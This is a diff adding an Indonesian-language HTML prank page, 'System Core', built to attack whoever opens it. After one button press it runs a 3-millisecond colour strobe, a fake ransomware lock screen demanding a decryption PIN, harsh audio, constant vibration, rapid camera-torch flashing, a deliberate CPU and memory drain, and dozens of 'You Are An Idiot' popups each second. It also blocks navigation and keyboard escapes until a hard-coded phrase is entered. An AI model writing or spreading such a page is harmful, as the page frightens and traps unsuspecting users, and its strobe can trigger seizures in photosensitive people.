@@ -1,0 +1,308 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>System Core</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; padding: 0;
+    background: #000; color: #fff;
+    font-family: 'Courier New', monospace;
+    overflow: hidden; height: 100vh;
+    display: flex; justify-content: center; align-items: center;
+    user-select: none; -webkit-user-select: none;
+  }
+  
+  /* TOMBOL AWAL */
+  #tekanAku {
+    padding: 30px 60px; font-size: 2.5em; font-weight: bold;
+    background: #111; color: #fff; border: 4px solid #fff; border-radius: 20px;
+    cursor: pointer; box-shadow: 0 0 20px rgba(255,255,255,0.2);
+    animation: denyut 1.5s infinite; z-index: 100;
+    display: flex; align-items: center; gap: 15px;
+  }
+  #tekanAku:active { transform: scale(0.95); }
+  #tekanAku svg { width: 40px; height: 40px; fill: currentColor; }
+
+  @keyframes denyut {
+    0% { transform: scale(1); }
+    50% { transform: scale(1.05); box-shadow: 0 0 50px rgba(255,255,255,0.5); }
+    100% { transform: scale(1); }
+  }
+
+  /* STROBE 3MS */
+  .strobe-overlay {
+    position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+    pointer-events: none; z-index: 9990; display: none;
+    mix-blend-mode: difference;
+  }
+  .strobe-active { animation: strobeAnim 0.003s infinite; }
+  @keyframes strobeAnim {
+    0% { background: rgba(255,255,255,1); }
+    33% { background: rgba(255,0,0,1); }
+    66% { background: rgba(0,255,255,1); }
+    100% { background: rgba(0,0,0,1); }
+  }
+
+  /* FAKE LOCK SCREEN */
+  #fakeLock {
+    display: none; position: fixed; top: 0; left: 0; width: 100vw; height: 100vh;
+    background: rgba(0,0,0,0.98); z-index: 10000;
+    flex-direction: column; justify-content: center; align-items: center;
+    border: 10px solid red; text-align: center;
+  }
+  
+  #fakeLock .warning-icon { width: 80px; height: 80px; fill: red; animation: blink 0.2s infinite; margin-bottom: 20px; }
+  #fakeLock h1 { color: #f00; font-size: 2em; text-shadow: 0 0 20px #f00; margin-bottom: 10px; }
+  #fakeLock p { color: #aaa; font-size: 1.2em; margin-bottom: 30px; }
+
+  .input-pin {
+    width: 80%; max-width: 300px; padding: 15px; font-size: 1.5em; text-align: center;
+    background: #000; color: #0f0; border: 3px solid #0f0; outline: none; letter-spacing: 5px;
+  }
+  .btn-pin {
+    background: #0f0; color: #000; border: none; padding: 15px 40px;
+    font-weight: bold; font-size: 1.5em; margin-top: 20px; cursor: pointer; box-shadow: 0 0 20px #0f0;
+  }
+  @keyframes blink { 50% { opacity: 0; } }
+
+  /* === POP-UP IDIOT RAKSASA (SVG ICON) === */
+  .idiot-popup {
+    position: fixed;
+    border: 6px solid #fff;
+    padding: 20px 30px;
+    font-weight: 900;
+    font-family: 'Impact', 'Arial Black', sans-serif;
+    z-index: 99999;
+    box-shadow: 0 0 50px currentColor, inset 0 0 20px currentColor;
+    white-space: nowrap;
+    pointer-events: none;
+    display: flex;
+    align-items: center;
+    gap: 15px;
+    text-shadow: 3px 3px 0 #000;
+    /* Animasi super brutal */
+    animation: discoDance 0.1s infinite alternate, discoColor 0.2s infinite alternate;
+  }
+
+  .idiot-popup svg {
+    width: 1.2em; height: 1.2em;
+    fill: currentColor;
+    animation: spinIcon 0.5s infinite linear;
+  }
+
+  /* Teks raksasa */
+  .idiot-popup .text {
+    font-size: 3em; /* Ukuran raksasa */
+  }
+
+  @keyframes spinIcon {
+    from { transform: rotate(0deg); }
+    to { transform: rotate(360deg); }
+  }
+
+  /* Animasi Gerak Disco (Lebih ekstrem) */
+  @keyframes discoDance {
+    0% { transform: translate(0, 0) rotate(-15deg) scale(1); }
+    50% { transform: translate(-15px, 15px) rotate(10deg) scale(1.2); }
+    100% { transform: translate(15px, -15px) rotate(15deg) scale(0.9); }
+  }
+
+  /* Animasi Warna Disco (Lebih cepat) */
+  @keyframes discoColor {
+    0% { background: #ff00ff; color: #0f0; }
+    20% { background: #00ffff; color: #f00; }
+    40% { background: #ffff00; color: #00f; }
+    60% { background: #ff0000; color: #0ff; }
+    80% { background: #00ff00; color: #f0f; }
+    100% { background: #0000ff; color: #ff0; }
+  }
+</style>
+</head>
+<body>
+
+  <button id="tekanAku">
+    <!-- Icon SVG Tombol -->
+    <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+    TEKAN AKU
+  </button>
+
+  <div class="strobe-overlay" id="strobeOverlay"></div>
+
+  <!-- LAYAR KUNCI PALSU -->
+  <div id="fakeLock">
+    <!-- Icon SVG Warning -->
+    <svg class="warning-icon" viewBox="0 0 24 24"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>
+    <h1>SYSTEM TERKUNCI</h1>
+    <p>Data Anda telah dienkripsi.<br>Masukkan kunci dekripsi.</p>
+    <input type="text" class="input-pin" id="secretPin" placeholder="PIN">
+    <br><button class="btn-pin" onclick="checkPin()">BUKA KUNCI</button>
+    <p style="margin-top: 20px; font-size: 0.8em; color: #f00;">Percobaan kabur akan mengakibatkan HP meledak.</p>
+  </div>
+
+  <video id="flashCam" autoplay playsinline style="width:1px; height:1px; opacity:0; position:absolute;"></video>
+
+<script>
+  // === 1. LOGIKA UTAMA ===
+  const tekanAku = document.getElementById('tekanAku');
+  const strobeOverlay = document.getElementById('strobeOverlay');
+  const fakeLock = document.getElementById('fakeLock');
+  const flashCam = document.getElementById('flashCam');
+  
+  let isStrobe = false;
+  let isPinCorrect = false;
+  let flashInterval;
+  let audioCtx;
+  let idiotInterval;
+  let memoryLeak = [];
+
+  tekanAku.addEventListener('click', async function() {
+    tekanAku.style.display = 'none';
+
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ 
+        video: { facingMode: 'environment' } 
+      });
+      flashCam.srcObject = stream;
+      await flashCam.play();
+      startDoomsday(stream.getVideoTracks()[0]);
+    } catch (err) {
+      startDoomsday(null);
+    }
+  });
+
+  function startDoomsday(track) {
+    isStrobe = true;
+    
+    // 1. Strobe & Fake Lock
+    strobeOverlay.style.display = 'block';
+    strobeOverlay.classList.add('strobe-active');
+    fakeLock.style.display = 'flex';
+    
+    // 2. Suara Disko (Square Wave Cepat)
+    audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    const osc = audioCtx.createOscillator();
+    const gainNode = audioCtx.createGain();
+    osc.type = 'square'; 
+    osc.frequency.setValueAtTime(400, audioCtx.currentTime);
+    osc.connect(gainNode);
+    gainNode.connect(audioCtx.destination);
+    gainNode.gain.setValueAtTime(0.3, audioCtx.currentTime);
+    osc.start();
+    setInterval(() => {
+      if (audioCtx && !isPinCorrect) {
+        osc.frequency.setValueAtTime(Math.random() * 1000 + 200, audioCtx.currentTime);
+      }
+    }, 50); // Lebih cepat
+
+    // 3. Getar Brutal
+    if ("vibrate" in navigator) {
+      setInterval(() => { 
+        if (!isPinCorrect) navigator.vibrate([500, 100, 500, 100, 1000]); 
+      }, 500);
+    }
+
+    // 4. Senter Nyala
+    if (track && track.getCapabilities().torch) {
+      let flashOn = false;
+      flashInterval = setInterval(async () => {
+        if (isPinCorrect) return;
+        try {
+          flashOn = !flashOn;
+          await track.applyConstraints({ advanced: [{ torch: flashOn }] });
+        } catch (e) {}
+      }, 15); 
+    }
+
+    // 5. Lag CPU + Memory Leak (Lebih Parah)
+    function lagLoop() {
+      if (isPinCorrect) return;
+      for (let j = 0; j < 100000; j++) { Math.sqrt(j); } // 100rb iterasi
+      memoryLeak.push(new Array(20000).fill('ZAMZZZ')); // Array 20rb
+      if (memoryLeak.length > 50) memoryLeak.shift();
+      requestAnimationFrame(lagLoop);
+    }
+    lagLoop();
+
+    // 6. POP-UP IDIOT RAKSASA (SPAWN LEBIH BANYAK)
+    idiotInterval = setInterval(() => {
+      if (isPinCorrect) return;
+      
+      for (let i = 0; i < 3; i++) { // 3 popup per spawn
+        const popup = document.createElement('div');
+        popup.className = 'idiot-popup';
+        
+        // SVG Icon Silang di dalam Popup
+        popup.innerHTML = `
+          <svg viewBox="0 0 24 24"><path d="M19 6.41L17.59 5 12 10.59 6.41 5 5 6.41 10.59 12 5 17.59 6.41 19 12 13.41 17.59 19 19 17.59 13.41 12z"/></svg>
+          <span class="text">You Are An Idiot</span>
+        `;
+        
+        // Posisi Agak ketengah biar raksasa
+        const x = Math.random() * (window.innerWidth - 300);
+        const y = Math.random() * (window.innerHeight - 150);
+        popup.style.left = x + 'px';
+        popup.style.top = y + 'px';
+        
+        setTimeout(() => {
+          if (popup.parentNode) popup.parentNode.removeChild(popup);
+        }, 1500); // Hilang lebih cepat
+        
+        document.body.appendChild(popup);
+      }
+    }, 100); // 100ms = 10 spawn per detik = 30 popup/detik
+  }
+
+  // === 2. SISTEM PIN ===
+  function checkPin() {
+    const input = document.getElementById('secretPin').value.toLowerCase().trim();
+    const pinBenar = "kalzy ganteng tolol";
+
+    if (input === pinBenar) {
+      isPinCorrect = true;
+      clearInterval(flashInterval);
+      clearInterval(idiotInterval);
+      document.querySelectorAll('.idiot-popup').forEach(el => el.remove());
+      
+      if (audioCtx) audioCtx.close();
+      if ("vibrate" in navigator) navigator.vibrate(0);
+      
+      document.body.innerHTML = "<h1 style='color:#0f0; text-align:center; margin-top:40vh; font-size:2em; text-shadow:0 0 20px #0f0;'>SISTEM DIMATIKAN.<br>Terima kasih Tuan. 😈</h1>";
+      setTimeout(() => { window.location.href = "about:blank"; }, 2000);
+    } else {
+      alert("PIN SALAH! HP akan di-restart paksa!");
+      document.getElementById('secretPin').value = "";
+      if ("vibrate" in navigator) navigator.vibrate([1000, 200, 1000, 200, 1000]);
+    }
+  }
+
+  // === 3. KUNCI TOTAL ===
+  history.pushState(null, null, location.href);
+  window.onpopstate = function () { 
+    if (!isPinCorrect) {
+      history.go(1);
+      if ("vibrate" in navigator) navigator.vibrate([200, 50, 200]);
+    }
+  };
+  
+  window.onbeforeunload = function() { 
+    if (!isPinCorrect) return "PIN BELUM DIMASUKIN! Yakin mau keluar?";
+  };
+  
+  document.addEventListener('keydown', function(e) {
+    if (!isPinCorrect) {
+      if (e.key === 'Escape' || e.key === 'F5' || (e.ctrlKey && e.key === 'w') || (e.ctrlKey && e.key === 'r')) {
+        e.preventDefault();
+      }
+    }
+  });
+
+  document.addEventListener('contextmenu', function(e) {
+    if (!isPinCorrect) e.preventDefault();
+  });
+
+</script>
+</body>
+</html>
